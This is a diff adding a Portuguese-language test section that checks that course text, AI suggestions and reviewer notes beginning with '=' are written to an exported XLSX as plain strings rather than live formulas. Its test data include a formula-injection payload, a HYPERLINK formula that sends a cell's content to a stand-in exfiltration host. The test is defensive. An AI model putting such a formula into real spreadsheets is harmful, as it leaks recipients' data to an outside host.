@@ -494,6 +494,91 @@ checar("apontamento de texto que nao casou continua sendo contado",
        m_visual["apontamentos_sem_casamento"] == 1)
 
 # --------------------------------------------------------------------------
+# A3 (2026-09-01): o XLSX entregue nao executa formula vinda do curso
+# --------------------------------------------------------------------------
+# O `openpyxl` decide o tipo da celula pelo VALOR: string que comeca com `=`
+# nao vira texto, vira celula de FORMULA de verdade, e o XML sai
+# `<c><f>1+1</f><v /></c>` — sem valor em cache, entao o Excel recalcula ao
+# abrir. Medido com a versao instalada (3.1.5): `=`, sim; `+`, `-` e `@`, nao.
+#
+# Tres campos livres alimentam essas celulas, e nenhum deles e nosso:
+# `trecho_original` vem do CURSO DO CLIENTE, `sugestao` vem da IA e
+# `observacao_revisor` vem de quem tria. E o XLSX e o artefato que o revisor
+# manda para fora.
+#
+# O dano provavel nao e seguranca, e CORRUPCAO DE ENTREGA: um curso de Excel
+# ou de estatistica tem trechos que comecam com `=`, e no relatorio eles
+# aparecem como valor calculado ou `#NAME?` — a coluna que existe para
+# conferir a correcao passa a mostrar outra coisa que nao o texto do curso.
+#
+# Estas verificacoes LEEM O XML GRAVADO, e nao o valor de volta pelo openpyxl:
+# reler pela mesma biblioteca devolveria a string e ficaria verde com o
+# defeito presente. Mesma razao de o `testar_legendas` comparar bytes.
+bloco("A3. O XLSX entregue nao executa formula vinda do curso")
+
+import io as _io                                              # noqa: E402
+import zipfile as _zip                                        # noqa: E402
+
+from openpyxl import Workbook                                 # noqa: E402
+
+from app.services.planilha import escrever_texto              # noqa: E402
+
+
+def _xml_da_planilha(valores, escritor) -> str:
+    wb = Workbook()
+    ws = wb.active
+    for i, v in enumerate(valores, start=1):
+        escritor(ws, i, 1, v)
+    buf = _io.BytesIO()
+    wb.save(buf)
+    buf.seek(0)
+    with _zip.ZipFile(buf) as z:
+        return z.read("xl/worksheets/sheet1.xml").decode("utf-8")
+
+
+_PERIGOSOS = [
+    "=1+1",
+    '=HYPERLINK("http://exfil.example/"&A1,"clique")',
+    "=SOMA(A1:A9)",
+]
+_INOFENSIVOS = ["+1", "-1", "@SUM(1)", "texto normal", "a = b"]
+
+_xml = _xml_da_planilha(_PERIGOSOS + _INOFENSIVOS, escrever_texto)
+checar("nenhuma celula de FORMULA no XML gravado — a barreira e o tipo da "
+       "celula, nao a sanitizacao do texto",
+       "<f>" not in _xml)
+
+# O texto continua EXATAMENTE o do cliente: o `=` nao foi removido, escapado
+# nem prefixado. Sanitizar trocaria um defeito por outro — o revisor precisa
+# ver o trecho como ele esta no curso.
+for _v in _PERIGOSOS:
+    _esperado = (_v.replace("&", "&amp;").replace("<", "&lt;")
+                 .replace(">", "&gt;"))
+    checar(f"e o texto {_v[:24]!r} chega INTEIRO, sem sanitizacao",
+           _esperado in _xml)
+
+# CONTROLE. Sem ele, esta secao ficaria verde numa versao do openpyxl que
+# nunca criasse `<f>` — provando nada. E a licao do coletor de CSP de
+# 2026-08-04: a medicao tem de acusar o defeito quando ele existe.
+_xml_cru = _xml_da_planilha(
+    ["=1+1"], lambda ws, l, c, v: ws.cell(row=l, column=c, value=v)
+)
+checar("CONTROLE: escrever pelo `ws.cell` direto AINDA produz formula",
+       "<f>" in _xml_cru)
+
+# Nao-texto continua nao-texto: forcar 's' num numero ou numa data destruiria
+# a formatacao da planilha, e o problema nunca foi deles.
+_wb = Workbook()
+_ws = _wb.active
+checar("numero continua NUMERO — a correcao so alcanca texto",
+       escrever_texto(_ws, 1, 1, 42).data_type == "n")
+checar("e string continua string",
+       escrever_texto(_ws, 2, 1, "42").data_type == "s")
+checar("caractere de controle continua sendo removido (o motivo original "
+       "desta funcao nao se perdeu)",
+       escrever_texto(_ws, 3, 1, "a\x0bb").value == "ab")
+
+# --------------------------------------------------------------------------
 print("\n" + "=" * 70)
 if _falhas:
     print(f"  {len(_falhas)} de {_total} verificacoes FALHARAM:")
